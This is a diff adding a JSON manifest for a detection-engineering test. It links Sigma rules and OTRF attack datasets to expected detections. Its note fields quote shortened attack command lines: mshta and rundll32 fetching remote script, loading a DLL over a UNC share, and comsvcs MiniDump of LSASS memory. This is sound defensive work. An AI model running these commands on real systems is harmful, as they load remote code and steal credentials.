@@ -1,0 +1,201 @@
+{
+ "sigma_commit": "97a340da810a1dc0a0f937caf462c912a9923528",
+ "sd_commit": "d9d40ef123d2c87d5d3df28c96bcab4f0faccc87",
+ "sources": [
+  {
+   "kind": "sigma_rule_yaml",
+   "path": "coverage/sigma-snapshot/net_connection_win_rundll32_net_connections.yml",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/rules/windows/process_creation/net_connection_win_rundll32_net_connections.yml",
+   "sha256": "eb22c396d43e207c3bcd5e97425d30ba4b31111127bce2e85863a1fb53c3d2d2"
+  },
+  {
+   "kind": "sigma_rule_yaml",
+   "path": "coverage/sigma-snapshot/proc_creation_win_mshta_http.yml",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/rules/windows/process_creation/proc_creation_win_mshta_http.yml",
+   "sha256": "8930fa3632fec016d1fb6940bfbe48139b255855eba26e5784da57db3dc77922"
+  },
+  {
+   "kind": "sigma_rule_yaml",
+   "path": "coverage/sigma-snapshot/proc_creation_win_mshta_javascript.yml",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/rules/windows/process_creation/proc_creation_win_mshta_javascript.yml",
+   "sha256": "8c6064c1479c823bf0a5fe2e94f123210d0ca567c5186f84c919e6597168821a"
+  },
+  {
+   "kind": "sigma_rule_yaml",
+   "path": "coverage/sigma-snapshot/proc_creation_win_mshta_susp_child_processes.yml",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/rules/windows/process_creation/proc_creation_win_mshta_susp_child_processes.yml",
+   "sha256": "5a12f32794940a258fe7a8febbe7a7008eec25dac5154ef4ab32bca74a192076"
+  },
+  {
+   "kind": "sigma_rule_yaml",
+   "path": "coverage/sigma-snapshot/proc_creation_win_rundll32_mshtml_runhtmlapplication.yml",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/rules/windows/process_creation/proc_creation_win_rundll32_mshtml_runhtmlapplication.yml",
+   "sha256": "61b53c6e7eedd34a5edf7e5e32434401845a6a9f4a7852ad845cab6a748e2b9d"
+  },
+  {
+   "kind": "sigma_rule_yaml",
+   "path": "coverage/sigma-snapshot/proc_creation_win_rundll32_obfuscated_ordinal_call.yml",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/rules/windows/process_creation/proc_creation_win_rundll32_obfuscated_ordinal_call.yml",
+   "sha256": "a0a4c687a6a17ba4fa01860a0629422cfa37659744cfb52b4fd64376cb5c6e5d"
+  },
+  {
+   "kind": "sigma_rule_yaml",
+   "path": "coverage/sigma-snapshot/proc_creation_win_rundll32_susp_activity.yml",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/rules/windows/process_creation/proc_creation_win_rundll32_susp_activity.yml",
+   "sha256": "c75c393984ff8e181a515d46e4597e04b1dcbe1400cb44ff514b08c325796c2e"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_mshta_http",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_mshta_http/",
+   "sha256_input": "0531f83f2cbace397484d1587bb713670dfd3d3b8a9d23f0b62aa7460c79b8c5",
+   "converted": "coverage/sigma-events/proc_creation_win_mshta_http.jsonl",
+   "n_events": 1,
+   "expected": [
+    "M1"
+   ],
+   "note": "mshta javascript:GetObject(script:https://...mshta.sct)"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_mshta_javascript",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_mshta_javascript/",
+   "sha256_input": "0531f83f2cbace397484d1587bb713670dfd3d3b8a9d23f0b62aa7460c79b8c5",
+   "converted": "coverage/sigma-events/proc_creation_win_mshta_javascript.jsonl",
+   "n_events": 1,
+   "expected": [
+    "M1"
+   ],
+   "note": "mshta javascript:GetObject(script:https://...mshta.sct)"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_rundll32_keymgr",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_rundll32_keymgr/",
+   "sha256_input": "918bcaaada3452e9462ef77eae9b6ed4dd17a64ecbda5bf6d3ef6f10eb72a776",
+   "converted": "coverage/sigma-events/proc_creation_win_rundll32_keymgr.jsonl",
+   "n_events": 1,
+   "expected": [
+    "— R1 không phủ module hệ thống + export named"
+   ],
+   "note": "rundll32 keymgr,KRShowKeyMgr"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_rundll32_mshtml_runhtmlapplication",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_rundll32_mshtml_runhtmlapplication/",
+   "sha256_input": "959f1c6380f819ef9bbf4f7abee972e6f531e917b1def9c2578aa1a66bcbe94b",
+   "converted": "coverage/sigma-events/proc_creation_win_rundll32_mshtml_runhtmlapplication.jsonl",
+   "n_events": 1,
+   "expected": [
+    "R1"
+   ],
+   "note": "cmd /c rundll32 javascript:...RunHTMLApplication"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_rundll32_process_dump_via_comsvcs",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_rundll32_process_dump_via_comsvcs/",
+   "sha256_input": "2755be2b48a84a877e2c9627b0fb905b89ad5e221a9607704f4c35e75e626b59",
+   "converted": "coverage/sigma-events/proc_creation_win_rundll32_process_dump_via_comsvcs.jsonl",
+   "n_events": 1,
+   "expected": [
+    "— không có rule comsvcs MiniDump; EID1 là powershell"
+   ],
+   "note": "powershell -> rundll32 comsvcs.dll MiniDump"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_rundll32_susp_activity",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_rundll32_susp_activity/",
+   "sha256_input": "3a8f2c7b440111ffc39ec3c5e12a5d16f8d88f825772666997f5f0c5025b795e",
+   "converted": "coverage/sigma-events/proc_creation_win_rundll32_susp_activity.jsonl",
+   "n_events": 1,
+   "expected": [
+    "— không có rule comsvcs MiniDump; EID1 là powershell"
+   ],
+   "note": "powershell & rundll32 comsvcs.dll MiniDump"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_rundll32_unc_path",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_rundll32_unc_path/",
+   "sha256_input": "edb7ac29bd6941986f7a67f0294e6a58ca6c7dc1e63dfcdfbd45258be7c972f8",
+   "converted": "coverage/sigma-events/proc_creation_win_rundll32_unc_path.jsonl",
+   "n_events": 1,
+   "expected": [
+    "R1 (UNC module)"
+   ],
+   "note": "rundll32 '\\\\172.16.205.1\\pwn\\test.dll,0'"
+  },
+  {
+   "kind": "sigma_regression",
+   "case": "proc_creation_win_rundll32_uncommon_dll_extension",
+   "tier": "captured",
+   "url": "https://github.com/SigmaHQ/sigma/blob/97a340da810a1dc0a0f937caf462c912a9923528/regression_data/rules/windows/process_creation/proc_creation_win_rundll32_uncommon_dll_extension/",
+   "sha256_input": "307ee7a230fa029dfe97d14f04d2bd8f7c8e26a5ef49f7fceca80f00a5cdaa20",
+   "converted": "coverage/sigma-events/proc_creation_win_rundll32_uncommon_dll_extension.jsonl",
+   "n_events": 1,
+   "expected": [
+    "R1"
+   ],
+   "note": "rundll32 javascript:...RunHTMLApplication"
+  },
+  {
+   "kind": "otrf_dataset",
+   "name": "psh_mshta_html_application_execution",
+   "tier": "captured",
+   "url": "https://github.com/OTRF/Security-Datasets/blob/d9d40ef123d2c87d5d3df28c96bcab4f0faccc87/datasets/atomic/windows/defense_evasion/host/psh_mshta_html_application_execution.zip",
+   "sha256_zip": "f734cd8d2043da8f9f49d86bea7b5bf35a8c87445aa44975a107936a543ae840",
+   "converted": "coverage/otrf-events/psh_mshta_html_application_execution.jsonl",
+   "n_events": 1553,
+   "expected": [
+    "M2"
+   ]
+  },
+  {
+   "kind": "otrf_dataset",
+   "name": "cmd_mshta_javascript_getobject_sct",
+   "tier": "captured",
+   "url": "https://github.com/OTRF/Security-Datasets/blob/d9d40ef123d2c87d5d3df28c96bcab4f0faccc87/datasets/atomic/windows/defense_evasion/host/cmd_mshta_javascript_getobject_sct.zip",
+   "sha256_zip": "976a705690dcc296ba132b9cd594c004265911e9e40d402c879dd06eddbbc057",
+   "converted": "coverage/otrf-events/cmd_mshta_javascript_getobject_sct.jsonl",
+   "n_events": 1151,
+   "expected": [
+    "M1"
+   ]
+  },
+  {
+   "kind": "otrf_dataset",
+   "name": "cmd_mshta_vbscript_execute_psh",
+   "tier": "captured",
+   "url": "https://github.com/OTRF/Security-Datasets/blob/d9d40ef123d2c87d5d3df28c96bcab4f0faccc87/datasets/atomic/windows/defense_evasion/host/cmd_mshta_vbscript_execute_psh.zip",
+   "sha256_zip": "f5f700bc986bbe73edcc209754b28a3e0ad38c56877f7fc5ed6fd04bc036d9f4",
+   "converted": "coverage/otrf-events/cmd_mshta_vbscript_execute_psh.jsonl",
+   "n_events": 1127,
+   "expected": [
+    "M1",
+    "M2"
+   ]
+  },
+  {
+   "kind": "otrf_dataset",
+   "name": "psh_lsass_memory_dump_comsvcs",
+   "tier": "captured",
+   "url": "https://github.com/OTRF/Security-Datasets/blob/d9d40ef123d2c87d5d3df28c96bcab4f0faccc87/datasets/atomic/windows/credential_access/host/psh_lsass_memory_dump_comsvcs.zip",
+   "sha256_zip": "0af9e920220d746432f0972be83ad057629695540aecd68c15869d190786e1ae",
+   "converted": "coverage/otrf-events/psh_lsass_memory_dump_comsvcs.jsonl",
+   "n_events": 184,
+   "expected": [
+    "(không có rule rundll32 comsvcs MiniDump trong bộ 12 rule)"
+   ]
+  }
+ ]
+}
